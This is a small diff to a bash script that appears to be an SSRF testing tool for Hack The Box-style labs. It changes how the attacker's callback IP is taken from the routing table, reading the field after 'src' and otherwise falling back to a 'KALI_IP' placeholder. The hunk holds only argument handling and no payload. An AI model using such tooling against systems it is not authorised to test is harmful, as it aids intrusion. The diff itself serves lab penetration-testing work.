@@ -16,7 +16,13 @@
 set -u
 
 TARGET_URL="${1:-}"
-CALLBACK="${2:-$(ip route get 1 2>/dev/null | awk '{print $7; exit}' || echo 'KALI_IP')}"
+# A fixed field index ($7) breaks on a VPN/tunnel default route with no
+# gateway hop - e.g. HTB's OpenVPN tun0 - where `ip route get 1` omits
+# the "via <gw> dev eth0" segment and shifts fields, silently grabbing
+# the trailing uid value instead of the real IP. Search for the field
+# after the literal "src" token instead, which works either way.
+CALLBACK="${2:-$(ip route get 1 2>/dev/null | awk '{for(i=1;i<=NF;i++) if ($i=="src") {print $(i+1); exit}}')}"
+[[ -z "$CALLBACK" ]] && CALLBACK="KALI_IP"
 OUT="${3:-/tmp/ssrf_$(date +%s)}"
 
 if [[ -z "$TARGET_URL" ]]; then
